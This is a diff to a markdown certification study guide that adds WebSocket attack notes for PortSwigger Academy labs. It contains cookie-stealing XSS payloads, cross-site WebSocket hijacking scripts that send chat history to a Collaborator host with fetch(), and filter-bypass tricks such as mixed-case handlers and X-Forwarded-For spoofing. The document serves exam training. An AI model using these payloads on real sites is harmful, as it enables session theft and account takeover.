@@ -2926,6 +2926,8 @@ Cookie: session=<WIENER-SESSION>
 
 ## WebSockets {#websockets}
 
+Exam-ready WebSocket payloads and bypass techniques from the verified write-up ([WebSockets](/posts/websockets/)), PortSwigger Academy, and the BSCP study repos. Only three PortSwigger WebSocket labs exist; they are covered first, followed by the extra exam-ready payloads, bypass cheat sheet, Burp workflow, and checklist.
+
 ### Lab: Manipulating WebSocket messages to exploit vulnerabilities
 
 **Payloads**
@@ -2938,6 +2940,12 @@ Cookie: session=<WIENER-SESSION>
 
 ```text
 {"user":"You","content":"<img src=1 oNeRrOr=fetch(`https://YOUR-COLLABORATOR.oastify.com/?c=`+encodeURIComponent(document.cookie))>"}
+```
+
+**Exam-ready alert proof (same message context):**
+
+```text
+{"user":"You","content":"<img src=1 oNeRrOr=alert`1`>"}
 ```
 
 - Write something in Live Chat, capture the WebSocket message in Burp Proxy → WebSocket history → Send to Repeater, change the message payload to inject XSS. The server HTML-encodes `<` and `>` but the event-handler check is case-sensitive, so `oNeRrOr` bypasses it. Backtick-delimited `fetch` avoids quote escaping. Swap `alert` for the cookie stealer whenever you want the support agent's session.
@@ -2984,11 +2992,143 @@ ws.onmessage = function(event) {
 </script>
 ```
 
-**Exam payload:**
+**Exam payload (standalone — host on the exploit server):**
 
-Same payload as above — host on the exploit server, deliver to the victim, check the Collaborator access log for chat messages containing the password reset secret, then log in as the victim.
+```javascript
+<script>
+var ws = new WebSocket('wss://YOUR-LAB-ID.web-security-academy.net/chat');
+ws.onopen = function() { ws.send('READY'); };
+ws.onmessage = function(event) {
+    fetch('https://YOUR-COLLABORATOR.oastify.com/log?c=' + encodeURIComponent(event.data), {method: 'POST', mode: 'no-cors'});
+};
+</script>
+```
 
-- The session cookie is `SameSite=None` with no CSRF token in the WebSocket handshake. A malicious page on a different origin can open a WebSocket to the target, the browser attaches the session cookie automatically, and the server sends the full chat history on connection. Read messages containing the reset secret, then authenticate as the victim.
+**Exam variant — POST-body exfiltration (DingyShark style):**
+
+```javascript
+<script>
+var ws = new WebSocket('wss://YOUR-LAB-ID.web-security-academy.net/chat');
+ws.onopen = function() { ws.send('READY'); };
+ws.onmessage = function(event) {
+    fetch('https://YOUR-COLLABORATOR.oastify.com', {
+        method: 'POST',
+        mode: 'no-cors',
+        body: event.data
+    });
+};
+</script>
+```
+
+- The session cookie is `SameSite=None` with no CSRF token in the WebSocket handshake. A malicious page on a different origin can open a WebSocket to the target, the browser attaches the session cookie automatically, and the server sends the full chat history on connection. Store the script on the exploit server → DELIVER TO VICTIM → check the Collaborator access log for chat messages containing the password reset secret, then log in as `carlos` with that secret.
+
+---
+
+### Exam-Ready WebSocket Payload Bank
+
+Extra payloads and variants from the write-up that apply across the three lab classes — use these when the lab's stock payload is filtered or when the exam target uses a different message shape.
+
+#### Basic XSS via WebSocket message
+
+```json
+{"message":"<img src=1 onerror='alert(1)'>"}
+```
+
+#### Case-bypass XSS / htmlEncode() bypass
+
+```json
+{"message":"<img src=1 oNeRrOr=alert`1`>"}
+```
+
+- The event-handler blocklist checks lowercase names only; mixed-case `oNeRrOr` still executes in the browser.
+
+#### Support-agent cookie stealer (message context)
+
+```text
+{"user":"You","content":"<img src=1 oNeRrOr=fetch(`https://YOUR-COLLABORATOR.oastify.com/?c=`+encodeURIComponent(document.cookie))>"}
+```
+
+#### Support-agent redirect stealer (handshake lab message context)
+
+```text
+{"message":"<img src=1 oNeRrOr=document.location=`https://YOUR-COLLABORATOR.oastify.com/?c=`+document.cookie>"}
+```
+
+#### Full WebSocket handshake with IP-spoofing header
+
+```http
+GET /chat HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Upgrade: websocket
+Connection: Upgrade
+Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+Sec-WebSocket-Version: 13
+Origin: https://YOUR-LAB-ID.web-security-academy.net
+X-Forwarded-For: 1.1.1.1
+Cookie: session=YOUR-SESSION-COOKIE
+```
+
+- In Burp Repeater the handshake request and WebSocket frames are separate: add/modify the header, click **Connect**/**Reconnect**, then send the message frame.
+
+#### Blind WebSocket data exfiltration (base64)
+
+```javascript
+<script>
+var ws = new WebSocket('wss://YOUR-LAB-ID.web-security-academy.net/chat');
+ws.onopen = function() { ws.send('READY'); };
+ws.onmessage = function(event) {
+    fetch('https://YOUR-COLLABORATOR.oastify.com/?data=' + btoa(event.data), {mode: 'no-cors'});
+};
+</script>
+```
+
+#### Alternate JSON XSS event payloads
+
+```json
+{"message":"<svg><animatetransform onbegin=alert(1)>"}
+```
+
+```json
+{"content":"<img src=1 onerror=alert`document.domain`>"}
+```
+
+#### WebSocket DOM XSS source note
+
+`WebSocket()` is listed in botesjuan's DOM XSS source/sink list alongside `postMessage()`, `eval()`, `document.write()`, `innerHTML`, and `JSON.parse()`. Any attacker-controlled value reaching `new WebSocket(...)` or handled in `onmessage` is a potential DOM XSS source/sink.
+
+### Bypass Techniques Cheat Sheet
+
+| Technique | Payload / Action | When to use |
+| :-- | :-- | :-- |
+| IP blacklist bypass | `X-Forwarded-For: 1.1.1.1` in the handshake, then Connect/Reconnect | Lab 2; repeated event-handler payloads got your IP blocked |
+| Case-sensitive event-handler filter bypass | `oNeRrOr` instead of `onerror` (also try `OnError`, `ONERROR`) | `htmlEncode()` escapes `<`/`>` and lowercase `onerror` is blocked |
+| Quote/parenthesis filter bypass | Backtick-delimited JavaScript: `` alert`1` `` or `` document.location=`https://YOUR-COLLABORATOR.oastify.com/?c=`+document.cookie `` | Quotes or parentheses are escaped/filtered |
+| `htmlEncode()` bypass | Mixed-case handler + backtick JS | Lab 2 frontend encoding blocks normal XSS payloads |
+| SameSite=None hijacking | No CSRF token in WS handshake + cross-origin cookie attached | Lab 3 CSWSH; session cookie is `SameSite=None; Secure; HttpOnly` |
+| Reconnect after handshake edit | Burp Repeater WebSocket tab → edit header → Connect/Reconnect → send frame | Handshake header changes only apply on a fresh connection |
+| Exfil encoding | `encodeURIComponent(event.data)` in query string or `fetch(..., {method:'POST', mode:'no-cors', body: event.data})` | Chat history contains quotes/newlines; POST body avoids URL issues |
+
+### Burp Workflow for WebSocket Labs & Exam
+
+1. Open the chat page in Burp Browser, open Live Chat, and send a normal message.
+2. Go to **Proxy → WebSocket history** (NOT HTTP history) and find the WebSocket handshake to `/chat`.
+3. Right-click → **Send to Repeater**.
+4. For the message-XSS lab: send the JSON message frame with the exam payload.
+5. For the handshake/IP-blacklist lab: add `X-Forwarded-For: 1.1.1.1` to the handshake request, click **Connect/Reconnect**, then send the message frame.
+6. For CSWSH: host the hijack script on the exploit server → **STORE** → **DELIVER TO VICTIM** → poll Collaborator/access logs for the password reset secret.
+
+### Exam Checklist for WebSockets
+
+| Item | Details |
+| :-- | :-- |
+| Find WS endpoint | Check WebSocket history in Burp Proxy (not HTTP history) |
+| Check handshake | Look for `SameSite=None` cookies, missing CSRF token, `Origin` header |
+| Test message XSS | Send `<img src=1 onerror=alert(1)>` through chat |
+| Test handshake bypass | Add `X-Forwarded-For: 1.1.1.1`, reconnect |
+| Test case bypass | Use `oNeRrOr`, `OnError`, `ONERROR` variants |
+| Test encoding bypass | Use backticks: `` alert`1` `` or `` document.location=`...` `` |
+| Exfiltrate data | Use `fetch()` in `onmessage` to send data to Collaborator |
+| WebSocket as DOM source | If user input reaches `new WebSocket(...)`, also test DOM XSS |
 
 ## Web Cache Poisoning {#web-cache-poisoning}
 
